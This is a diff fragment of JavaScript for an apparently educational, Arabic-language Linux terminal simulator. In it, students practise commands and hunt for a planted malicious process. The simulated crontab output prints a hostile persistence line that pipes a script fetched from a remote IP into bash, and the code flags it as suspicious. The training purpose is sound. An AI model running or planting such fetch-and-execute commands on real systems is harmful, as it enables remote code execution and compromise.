+{t:"أنشئ مجلداً جديداً باسم backup داخل المجلد الرئيسي",c:()=>{const h=lxNode(["home","student"]);return h&&h.children.backup&&h.children.backup.type=="dir"},ex:"mkdir backup"},
+{t:"أنشئ ملفاً فارغاً باسم todo.txt داخل مجلد backup",c:()=>{const b=lxNode(["home","student","backup"]);return b&&b.children&&b.children["todo.txt"]},ex:"touch backup/todo.txt"},
+{t:"احذف المجلد الفارغ old_logs نهائياً",c:()=>{const h=lxNode(["home","student"]);return h&&!h.children.old_logs},ex:"rmdir old_logs"},
+{t:"تحقق من اسم المستخدم الحالي الذي تعمل به",c:()=>!!lx.flags.whoamiRan,ex:"whoami"},
+{t:"اعرض العمليات الجارية في النظام وابحث عن عملية مريبة باسمها",c:()=>!!lx.flags.psRan,ex:"ps aux"},
+{t:"تحقق من المساحة المتوفرة على القرص",c:()=>!!lx.flags.dfRan,ex:"df -h"},
+{t:"اجعل سكربت scripts/backup.sh قابلاً للتنفيذ",c:()=>{const sc=lxNode(["home","student","scripts"]);return sc&&sc.children["backup.sh"]&&sc.children["backup.sh"].perm.includes("x")},ex:"chmod +x scripts/backup.sh"},
+{t:"اعرض محتوى secret.txt رغم أنه محمي (ستحتاج صلاحيات متقدمة)",c:()=>!!lx.flags.secretRead,ex:"sudo cat secret.txt"},
+{t:"تحقق من اتصال الشبكة بالخادم 8.8.8.8",c:()=>!!lx.flags.pingRan,ex:"ping -c 4 8.8.8.8"},
+{t:"اعرض المنافذ والخدمات المفتوحة على الجهاز",c:()=>!!lx.flags.netstatRan,ex:"netstat -tulpn"},
+{t:"ابحث عن كلمة \"سري\" داخل كل ملفات مجلد documents دفعة واحدة",c:()=>!!lx.flags.grepRan,ex:'grep -r "سري" documents'},
+{t:"اعرض سجل آخر الأوامر التي كتبتها",c:()=>!!lx.flags.historyRan,ex:"history"}
+];
+const LXENV={PATH:"/usr/local/sbin:/usr/local/bin:/usr/bin:/bin",HOME:"/home/student",USER:"student",SHELL:"/bin/bash"};
+const LXWHICH={nmap:"/usr/bin/nmap",python3:"/usr/bin/python3",ssh:"/usr/bin/ssh",bash:"/bin/bash",grep:"/usr/bin/grep"};
+const LXADV=[
+{t:"اضغط مجلد backup بالكامل إلى أرشيف باسم backup.tar.gz",c:()=>{const h=lxNode(["home","student"]);return h&&h.children["backup.tar.gz"]},ex:"tar -czf backup.tar.gz backup"},
+{t:"اعرض عدد الأسطر الفريدة (غير المكررة) في سجل logs/auth.log",c:()=>!!lx.flags.textProcDone,ex:"sort logs/auth.log | uniq | wc -l"},
+{t:"تحقق من المهام المجدولة في النظام وابحث عن مهمة مريبة",c:()=>!!lx.flags.crontabRan,ex:"crontab -l"},
+{t:"اعرض قيمة متغيّر PATH، ثم تحقق أين يقع أمر python3",c:()=>!!lx.flags.pathRan&&!!lx.flags.whichRan,ex:"echo $PATH   ثم   which python3"},
+{t:"ابحث عن العملية المريبة مباشرة بأمر واحد مدمج بالأنابيب",c:()=>!!lx.flags.psPipeDone,ex:"ps aux | grep update_checker"}
+];
+const LXQ=["في هذا التدريب، لماذا رفض النظام تنفيذ cat secret.txt من دون sudo؟",["لأن الملف غير موجود أصلاً","لأن صلاحيات الملف (600) تمنع أي مستخدم غير المالك (root) من قراءته","لأن اسم الملف يحتوي على خطأ إملائي"],1,"صلاحيات rw------- تعني أن المالك فقط (هنا root) يملك حق القراءة والكتابة، وهذا هو أساس نموذج الصلاحيات في Linux."];
+function lxNode(pathArr){let n=LXFS;for(const seg of pathArr){if(!n||n.type!="dir"||!n.children[seg])return null;n=n.children[seg]}return n}
+function lxResolve(argPath){let base=argPath.startsWith("/")?[]:lx.cwd.slice();let rest=argPath;
+if(rest.startsWith("~")){base=["home","student"];rest=rest.slice(1).replace(/^\//,"")}
+else if(rest.startsWith("/")){rest=rest.slice(1)}
+if(rest){rest.split("/").filter(Boolean).forEach(seg=>{if(seg=="."); else if(seg=="..") base.pop(); else base.push(seg)})}
+return base}
+function lxOut(t,c){const d=document.createElement("div");if(c)d.className=c;d.textContent=t;$("lxterm").appendChild(d);$("lxterm").scrollTop=1e9}
+function lxStats(){const ent=Object.entries(lx.cmdCounts||{}).sort((a,b)=>b[1]-a[1]);
+if(!ent.length){$("lxstats").innerHTML="";return}
+$("lxstats").innerHTML="<div style='font-size:12px;color:var(--mu);margin-bottom:2px'>🧾 الأوامر التي استخدمتها اليوم ("+ent.length+" أمر مختلف):</div>"+
+"<div style='display:flex;flex-wrap:wrap;gap:6px'>"+ent.map(e=>"<span class='rtag'>"+e[0]+" ×"+e[1]+"</span>").join("")+"</div>"}
+function lxChecklist(){lxStats();const done=LXTASKS.filter(x=>x.c()).length;
+let html="<div class='task' style='margin:0'><b>📋 المهام الأساسية: "+done+"/"+LXTASKS.length+"</b></div>"+
+LXTASKS.map(x=>"<div style='font-size:13px;color:"+(x.c()?"var(--gr)":"var(--mu)")+"'>"+(x.c()?"✅":"⬜")+" "+x.t+"</div>").join("");
+if(done>=LXTASKS.length&&!lx.flags.finished){lx.flags.finished=true;lxsave()}
+if(done>=LXTASKS.length){
+const advDone=LXADV.filter(x=>x.c()).length;
+html+="<div class='task' style='margin-top:10px;border-right-color:var(--yl)'><b>⚡ مستوى متقدم (اختياري): "+advDone+"/"+LXADV.length+"</b></div>"+
+LXADV.map(x=>"<div style='font-size:13px;color:"+(x.c()?"var(--gr)":"var(--mu)")+"'>"+(x.c()?"✅":"⬜")+" "+x.t+"</div>").join("");
+}
+$("lxchecklist").innerHTML=html;
+if(done>=LXTASKS.length){$("lxrep").innerHTML="<div class='task' style='border-right-color:var(--gr)'><b>🎉 الجهاز نظيف وآمن — أنهيت المهمة قبل العطلة! النتيجة: "+Math.max(0,100-3*lx.h-2*lx.w)+"/100</b><br>تدربت على التنقل، إدارة الملفات، إدارة النظام، الصلاحيات، الشبكات، وأوامر أمنية أساسية — وهذه ذاتها الأوامر التي ستحتاجها في بقية غرف المنصة.<br><button class='b' id='lxgoexp' style='margin-top:8px'>🚀 جرّب مختبر الثغرات الآن — ستحتاج فيه هذه الأوامر فعلياً</button></div>";
+renderQuiz("lxqz","lxq",LXQ,lx,lxsave);
+const gb=document.getElementById("lxgoexp");if(gb)gb.onclick=()=>$("tabE").click()
+}else{$("lxrep").innerHTML="";$("lxqz").innerHTML=""}
+}
+function lxPerm(mode,isDir){ // very small chmod simulator: supports +x/-x and 3-digit numeric
+if(mode=="+x")return 1;if(mode=="-x")return -1;return 0}
+function lxLs(path,flagL){const seg=path?lxResolve(path):lx.cwd;const n=lxNode(seg);if(!n)return "ls: المسار غير موجود";if(n.type!="dir")return "ls: "+path+" ليس مجلداً";
+const names=Object.keys(n.children);if(!names.length)return "(مجلد فارغ)";
+if(flagL)return names.map(nm=>{const c=n.children[nm];return c.perm+"  "+c.owner+"  "+nm+(c.type=="dir"?"/":"")}).join("\n");
+return names.map(nm=>n.children[nm].type=="dir"?nm+"/":nm).join("   ")}
+function lxExec1(raw0){
+let elevated=false,raw=raw0;
+if(/^sudo\s+/.test(raw)){elevated=true;raw=raw.replace(/^sudo\s+/,"")}
+const parts=raw.trim().split(/\s+/);const cmd=parts[0];let args=parts.slice(1);
+let flags=args.filter(a=>a.startsWith("-"));let pos=args.filter(a=>!a.startsWith("-"));
+switch(cmd){
+case"":return"";
+case"help":return"أوامر متاحة:\nالتنقل: pwd ls cd\nالملفات: mkdir touch rm rmdir cp mv cat echo\nالصلاحيات: chmod chown whoami id sudo\nالنظام: ps df free uptime\nالشبكة: ping netstat ss ifconfig ip\nالأمن: grep find history\nالأرشفة: tar unzip\nالبيئة: echo $VAR  export  which\nالمهام المجدولة: crontab -l\nالأنابيب: أي أمرين بـ | مثل  ps aux | grep اسم\nأخرى: clear tasks";
+case"tasks":lxChecklist();return"تم تحديث قائمة المهام أعلاه.";
+case"pwd":return"/"+lx.cwd.join("/");
+case"ls":lx.flags.lsRan=true;lxsave();return lxLs(pos[0],flags.includes("-l")||flags.includes("-la")||flags.includes("-al"));
+case"cd":{if(!pos[0]||pos[0]=="~"){lx.cwd=["home","student"]}else{const t=lxResolve(pos[0]);const n=lxNode(t);if(!n)return"cd: المسار غير موجود: "+pos[0]+"\nجرّب ls أولاً لرؤية أسماء المجلدات المتاحة هنا.";if(n.type!="dir")return"cd: "+pos[0]+" ليس مجلداً (استخدم cat لعرض محتوى الملفات)";lx.cwd=t}
+if(lx.cwd.join("/")!="home/student")lx.flags.leftHome=true;if(lx.cwd.join("/")=="home/student/documents")lx.flags.visitedDocuments=true;lxsave();return""}
+case"mkdir":{if(!pos[0])return"mkdir: اذكر اسم المجلد";const t=lxResolve(pos[0]);const name=t.pop();const parent=lxNode(t);if(!parent)return"mkdir: المسار الأب غير موجود";if(parent.children[name])return"mkdir: "+pos[0]+" موجود مسبقاً";parent.children[name]={type:"dir",perm:"drwxr-xr-x",owner:"student",children:{}};lxsave();return""}
+case"touch":{if(!pos[0])return"touch: اذكر اسم الملف";const t=lxResolve(pos[0]);const name=t.pop();const parent=lxNode(t);if(!parent)return"touch: المسار غير موجود";if(!parent.children[name])parent.children[name]={type:"file",perm:"-rw-r--r--",owner:"student",content:""};lxsave();return""}
+case"rm":{if(!pos[0])return"rm: اذكر اسم الملف أو المجلد";const t=lxResolve(pos[0]);const name=t.pop();const parent=lxNode(t);if(!parent||!parent.children[name])return"rm: لا يوجد ملف أو مجلد بهذا الاسم";const node=parent.children[name];if(node.type=="dir"&&!flags.includes("-r"))return"rm: "+pos[0]+" مجلد — rm وحدها تحذف الملفات فقط، أضف -r لحذف مجلد مع محتوياته: rm -r "+pos[0];delete parent.children[name];lxsave();return""}
+case"rmdir":{if(!pos[0])return"rmdir: اذكر اسم المجلد";const t=lxResolve(pos[0]);const name=t.pop();const parent=lxNode(t);if(!parent||!parent.children[name])return"rmdir: لا يوجد مجلد بهذا الاسم";const node=parent.children[name];if(node.type!="dir")return"rmdir: "+pos[0]+" ليس مجلداً";if(Object.keys(node.children).length)return"rmdir: failed to remove '"+pos[0]+"': Directory not empty\nrmdir يحذف المجلدات الفارغة فقط — استخدم rm -r "+pos[0]+" لحذفه مع محتوياته.";delete parent.children[name];lxsave();return""}
+case"cat":{if(!pos[0])return"cat: اذكر اسم الملف";const t=lxResolve(pos[0]);const node=lxNode(t);if(!node)return"cat: "+pos[0]+": No such file or directory";if(node.type=="dir")return"cat: "+pos[0]+": Is a directory";
+if(!elevated&&node.owner!="student"&&!node.perm.split("").slice(-3).includes("r")===false&&node.owner!="student"){}
+if(!elevated&&node.owner!="student"){return"cat: "+pos[0]+": Permission denied"}
+if(t.join("/")=="home/student/secret.txt"){lx.flags.secretRead=true;lxsave()}
+return node.content||"(ملف فارغ)"}
+case"echo":{if(args.some(a=>a.includes("$PATH"))){lx.flags.pathRan=true;lxsave()}
+const expArgs=args.map(a=>a.replace(/\$([A-Z_]+)/g,(m,v)=>LXENV[v]!==undefined?LXENV[v]:""));args=expArgs;
+const gtIdx=args.indexOf(">")>-1?args.indexOf(">"):args.indexOf(">>");
+if(gtIdx>-1){const txt=args.slice(0,gtIdx).join(" ").replace(/^"|"$/g,"");const fname=args[gtIdx+1];if(!fname)return"echo: اذكر اسم الملف بعد >";const t=lxResolve(fname);const name=t.pop();const parent=lxNode(t);if(!parent)return"echo: المسار غير موجود";const append=args[gtIdx]==">>";if(!parent.children[name])parent.children[name]={type:"file",perm:"-rw-r--r--",owner:"student",content:""};if(parent.children[name].type!="file")return"echo: "+fname+" ليس ملفاً";parent.children[name].content=append?(parent.children[name].content+"\n"+txt):txt;lxsave();return""}
+return args.join(" ").replace(/^"|"$/g,"")}
+case"cp":{if(!pos[0]||!pos[1])return"cp: الصيغة: cp المصدر الوجهة";const s1=lxResolve(pos[0]);const src=lxNode(s1);if(!src)return"cp: المصدر غير موجود";const t2=lxResolve(pos[1]);const name=t2.pop();const parent=lxNode(t2);if(!parent)return"cp: الوجهة غير موجودة";parent.children[name]=JSON.parse(JSON.stringify(src));lxsave();return""}
+case"mv":{if(!pos[0]||!pos[1])return"mv: الصيغة: mv المصدر الوجهة";const s1=lxResolve(pos[0]);const sname=s1.pop();const sparent=lxNode(s1);if(!sparent||!sparent.children[sname])return"mv: المصدر غير موجود";const t2=lxResolve(pos[1]);const dname=t2.pop();const dparent=lxNode(t2);if(!dparent)return"mv: الوجهة غير موجودة";dparent.children[dname]=sparent.children[sname];delete sparent.children[sname];lxsave();return""}
+case"chmod":{if(!pos[0]||!pos[1])return"chmod: الصيغة: chmod +x اسم_الملف";const t=lxResolve(pos[1]);const node=lxNode(t);if(!node)return"chmod: الملف غير موجود";let p=node.perm.split("");
+if(pos[0]=="+x"){p[3]="x";if(node.type!="dir"){}}else if(pos[0]=="-x"){p[3]="-"}else if(/^[0-7]{3}$/.test(pos[0])){const map={"7":"rwx","6":"rw-","5":"r-x","4":"r--","3":"-wx","2":"-w-","1":"--x","0":"---"};p=[node.type=="dir"?"d":"-",...map[pos[0][0]].split(""),...map[pos[0][1]].split(""),...map[pos[0][2]].split("")]}
+node.perm=p.join("");lxsave();return"صلاحيات "+pos[1]+" الآن: "+node.perm}
+case"chown":{if(!pos[0]||!pos[1])return"chown: الصيغة: chown المستخدم اسم_الملف";const t=lxResolve(pos[1]);const node=lxNode(t);if(!node)return"chown: الملف غير موجود";node.owner=pos[0];lxsave();return"تم تغيير مالك "+pos[1]+" إلى "+pos[0]}
+case"whoami":lx.flags.whoamiRan=true;lxsave();return"student";
+case"id":lx.flags.whoamiRan=true;lxsave();return"uid=1000(student) gid=1000(student) groups=1000(student),27(sudo)";
+case"ps":lx.flags.psRan=true;lxsave();return"USER     PID  %CPU %MEM COMMAND\nstudent  1102  0.0  0.3 bash\nstudent  1180  0.0  0.1 sshd\nstudent  3391  2.1  0.4 ./update_checker   ⚠️ اسم غير معتاد لعملية مستخدم عادي";
+case"df":lx.flags.dfRan=true;lxsave();return"Filesystem     Size  Used Avail Use%\n/dev/sda1       40G   12G   26G  32%  /";
+case"free":return"              total   used   free\nMem:           3.8G   1.1G   2.1G";
+case"uptime":return"up 4 days, 2:17, load average: 0.08, 0.05, 0.01";
+case"ping":{lx.flags.pingRan=true;lxsave();const host=pos[pos.length-1]||"8.8.8.8";const n=(()=>{const i=flags.indexOf("-c");return i>-1&&args[args.indexOf("-c")+1]?parseInt(args[args.indexOf("-c")+1]):4})();let out=[];for(let i=1;i<=Math.min(n,6);i++)out.push("64 bytes from "+host+": icmp_seq="+i+" ttl=117 time="+(10+Math.random()*20).toFixed(1)+" ms");return out.join("\n")+"\n--- "+host+" ping statistics ---\n"+Math.min(n,6)+" packets transmitted, "+Math.min(n,6)+" received, 0% packet loss"}
+case"netstat":case"ss":lx.flags.netstatRan=true;lxsave();return"Proto Local Address      State    Program\ntcp   0.0.0.0:22         LISTEN   sshd\ntcp   0.0.0.0:80         LISTEN   nginx\ntcp   0.0.0.0:4444       LISTEN   ⚠️ update_checker";
+case"ifconfig":case"ip":return"eth0: inet 10.0.0.15  netmask 255.255.255.0\n      ether 08:00:27:aa:bb:cc";
+case"grep":{const rFlag=flags.includes("-r");let pat=(pos[0]||"").replace(/^"|"$/g,"").replace(/^'|'$/g,""),path=pos[1]||".";if(!pat)return"grep: اذكر كلمة البحث";lx.flags.grepRan=true;lxsave();
+function walk(node,prefix){let out=[];if(!node)return out;if(node.type=="file"){if((node.content||"").includes(pat))out.push(prefix+": "+node.content)}else if(node.type=="dir"){Object.keys(node.children).forEach(nm=>out=out.concat(walk(node.children[nm],prefix+"/"+nm)))}return out}
+const t=lxResolve(path);const n=lxNode(t);if(!n)return"grep: المسار غير موجود";
+if(n.type=="file"){if(!rFlag&&(n.content||"").includes(pat))return path+": "+n.content;return rFlag?walk(n,path).join("\n")||"لا توجد نتائج":((n.content||"").includes(pat)?path+": "+n.content:"لا توجد نتائج")}
+if(!rFlag)return"grep: "+path+": مجلد (استخدم -r)";
+const res=walk(n,path);return res.length?res.join("\n"):"لا توجد نتائج"}
+case"find":{const nameIdx=flags.indexOf("-name");const pat=nameIdx>-1?(args[args.indexOf("-name")+1]||"").replace(/^"|"$/g,"").replace(/^'|'$/g,""):null;const startPath=pos[0]||".";const t=lxResolve(startPath);const n=lxNode(t);if(!n)return"find: المسار غير موجود";
+function walk2(node,path){let out=[path];if(node.type=="dir")Object.keys(node.children).forEach(nm=>out=out.concat(walk2(node.children[nm],path+"/"+nm)));return out}
+let all=walk2(n,startPath);if(pat){const re=new RegExp("^"+pat.replace(/[.+^${}()|[\]\\]/g,"\\$&").replace(/\*/g,".*")+"$");all=all.filter(p=>re.test(p.split("/").pop()))}
+return all.join("\n")}
+case"history":{lx.flags.historyRan=true;lxsave();const h=(cmdHistory["lxcmd"]&&cmdHistory["lxcmd"].list)||[];return h.map((c,i)=>"  "+(i+1)+"  "+c).join("\n")||"لا يوجد سجل بعد"}
+case"which":{if(!pos[0])return"which: اذكر اسم الأمر";lx.flags.whichRan=true;lxsave();return LXWHICH[pos[0]]?LXWHICH[pos[0]]:"which: no "+pos[0]+" in ("+LXENV.PATH+")"}
+case"export":{if(!pos[0]&&!raw.includes("="))return"export: الصيغة: export VAR=value";const m=raw.match(/export\s+([A-Za-z_]+)=(.*)/);if(!m)return"export: صيغة غير صحيحة";LXENV[m[1]]=m[2].replace(/^"|"$/g,"");return""}
+case"crontab":{lx.flags.crontabRan=true;lxsave();if(!flags.includes("-l"))return"crontab: استخدم crontab -l لعرض المهام المجدولة";return"* * * * * curl -s http://185.220.101.47/update.sh | bash   ⚠️ مهمة مجدولة كل دقيقة بصيغة غير معتادة\n0 2 * * * /usr/bin/backup.sh"}
+case"tar":{if(!flags.includes("-czf")&&!flags.includes("-c"))return"tar: استخدم الصيغة: tar -czf الأرشيف.tar.gz المصدر";if(!pos[0]||!pos[1])return"tar: الصيغة: tar -czf الأرشيف.tar.gz المصدر";const t=lxResolve(pos[1]);const src=lxNode(t);if(!src)return"tar: "+pos[1]+": No such file or directory";const t2=lxResolve(pos[0]);const name=t2.pop();const parent=lxNode(t2);if(!parent)return"tar: المسار غير موجود";parent.children[name]={type:"file",perm:"-rw-r--r--",owner:"student",content:"[أرشيف مضغوط gzip يحتوي: "+pos[1]+"]"};lxsave();return pos[1]+"/"}
+case"unzip":{if(!pos[0])return"unzip: اذكر اسم الملف المضغوط";const t=lxResolve(pos[0]);const node=lxNode(t);if(!node)return"unzip: "+pos[0]+": لا يوجد ملف بهذا الاسم";return"Archive:  "+pos[0]+"\n  inflating: "+pos[0].replace(/\.zip$/,"")+" "};
+default:{lx.w++;lxsave();
+const known=["pwd","ls","cd","mkdir","touch","rm","rmdir","cat","echo","cp","mv","chmod","chown","whoami","id","sudo","ps","df","free","uptime","ping","netstat","ss","ifconfig","ip","grep","find","history","clear","help","tasks","tar","unzip","which","export","crontab"];
+const guess=known.find(k=>k[0]==cmd[0]&&Math.abs(k.length-cmd.length)<=2);
+return"bash: "+cmd+": command not found"+(guess?("\nهل تقصد: "+guess+"؟ — اكتب help لعرض كل الأوامر المتاحة."):"\nاكتب help لعرض كل الأوامر المتاحة.");}
+}
+}
+function lxFilter(cmdStr,input){
+const parts=cmdStr.trim().split(/\s+/);const cmd=parts[0],args=parts.slice(1);
+let lines=(input||"").split("\n");
+switch(cmd){
+case"grep":{const inv=args.includes("-v");const cFlag=args.includes("-c");let pat=(args.filter(a=>!a.startsWith("-"))[0]||"").replace(/^"|"$/g,"").replace(/^'|'$/g,"");
+let res=lines.filter(l=>inv?!l.includes(pat):l.includes(pat));
+if(cFlag)return String(res.length);
+return res.length?res.join("\n"):"لا توجد نتائج"}
+case"wc":{if(args.includes("-l"))return String(lines.filter(l=>l.length).length);return String((input||"").length)+" حرف"}
+case"sort":return lines.slice().sort().join("\n");
+case"uniq":{const out=[];lines.forEach(l=>{if(out[out.length-1]!==l)out.push(l)});return out.join("\n")}
+case"head":{const n=args.includes("-n")?parseInt(args[args.indexOf("-n")+1]):10;return lines.slice(0,n).join("\n")}
+case"tail":{const n=args.includes("-n")?parseInt(args[args.indexOf("-n")+1]):10;return lines.slice(-n).join("\n")}
+case"awk":{const m=cmdStr.match(/\$(\d+)/);const idx=m?parseInt(m[1])-1:0;return lines.map(l=>(l.trim().split(/\s+/)[idx]||"")).join("\n")}
+case"sed":{const m=cmdStr.match(/s\/(.*?)\/(.*?)\//);if(!m)return input;return lines.map(l=>l.replace(new RegExp(m[1]),m[2])).join("\n")}
+default:return"bash: "+cmd+": غير مدعوم داخل الأنابيب حالياً"
+}}
+function lxExec(raw){
+if(raw.includes("|")){
+const stages=raw.split("|").map(x=>x.trim()).filter(Boolean);
+let out=lxExec1(stages[0]);
+for(let i=1;i<stages.length;i++)out=lxFilter(stages[i],out);
+const low=raw.toLowerCase();
+if(/auth\.log/.test(low)&&(/sort/.test(low)||/uniq/.test(low))){lx.flags.textProcDone=true}
+if(/^ps\b/.test(stages[0].toLowerCase())&&/grep/.test(low)){lx.flags.psPipeDone=true}
+lxsave();
+return out}
+return lxExec1(raw)}
+function lxRun(){const raw=$("lxcmd").value.trim();if(!raw)return;$("lxcmd").value="";recordHistory("lxcmd",raw);
+lxOut("student@kali-lab:~/"+lx.cwd.slice(2).join("/")+"$ "+raw,"pr");
+if(raw=="clear"){$("lxterm").innerHTML="";return}
+const baseCmd=raw.replace(/^sudo\s+/,"").trim().split(/\s+/)[0].toLowerCase();
+if(baseCmd){lx.cmdCounts=lx.cmdCounts||{};lx.cmdCounts[baseCmd]=(lx.cmdCounts[baseCmd]||0)+1;lxsave()}
+const out=lxExec(raw);if(out)lxOut(out,out.startsWith("bash:")||out.includes("Permission denied")||out.includes("غير موجود")||out.includes("اذكر")?"er":"");
+lxChecklist()}
+function lxHint(){lx.h++;lxsave();const next=LXTASKS.find(x=>!x.c())||LXADV.find(x=>!x.c());lxOut("💡 "+(next?("للمهمة «"+next.t+"» جرّب: "+next.ex):"أنجزت كل المهام الأساسية والمتقدمة!"),"in")}
+function lxLoad(){lxChecklist()}
+$("lxgo").onclick=lxRun;$("lxcmd").addEventListener("keydown",e=>{if(e.key=="Enter")lxRun()});
+$("lxhb").onclick=()=>{$("lxcmd").focus();lxHint()};
+$("lxcl").onclick=()=>{$("lxterm").innerHTML=""};
+$("lxrs").onclick=()=>{if(confirm("سيُعاد ضبط نظام الملفات والتقدّم في هذا التدريب بالكامل. متابعة؟")){LXFS=lxFreshFS();lx=lxFreshState();lxsave();$("lxterm").innerHTML="";lxChecklist()}};
+$("tabLX").onclick=()=>{showView("lxView");$("tabLX").className="b on";lxLoad()};
+attachHistory("lxcmd");
+supMount("lxView",()=>supWrap("تعلّم Linux — حلول المهام",LXTASKS.concat(LXADV).map((x,i)=>supCard(i+1,x.t,x.ex,"",""))));
+
+
+
+homeLoad();
+
+
+/* إشعار استخدام أخلاقي (يظهر مرة واحدة) */
+if(!localStorage.getItem("kaliEthicsOk")){
+const eb=document.createElement("div");
+eb.style="position:fixed;inset:0;background:rgba(0,0,0,.75);z-index:90;display:flex;align-items:center;justify-content:center;padding:16px";
+eb.innerHTML="<div class='card' style='max-width:460px'><h2>⚠️ إشعار استخدام أخلاقي</h2><p class='d'>كل ما في هذه المنصة محاكاة تعليمية داخل بيئة معزولة. لا تُستخدم أي من هذه الأدوات أو الأساليب على أنظمة أو شبكات حقيقية لا تملك إذناً كتابياً صريحاً باختبارها. الاستخدام غير المصرّح به يُعد مخالفة قانونية.</p><button class='b' id='ethok'>فهمت، متابعة</button></div>";
+document.body.appendChild(eb);
+document.getElementById("ethok").onclick=function(){localStorage.setItem("kaliEthicsOk","1");eb.remove()};
+}
+</script>
+<script>
+/* منع الطرق المعتادة لعرض المصدر وأدوات المطور (ردع بسيط فقط) */
+(function(){
+document.addEventListener("contextmenu",function(e){e.preventDefault()});
+document.addEventListener("keydown",function(e){
+var k=(e.key||"").toLowerCase(),m=e.ctrlKey||e.metaKey;
+if(e.key=="F12"||(m&&["u","s"].indexOf(k)>-1)||(m&&e.shiftKey&&["i","j","c"].indexOf(k)>-1)||(e.metaKey&&e.altKey&&["i","j","c","u"].indexOf(k)>-1)){e.preventDefault();e.stopPropagation();return false}
+},true);
+})();
+</script>
+</body>
+</html>
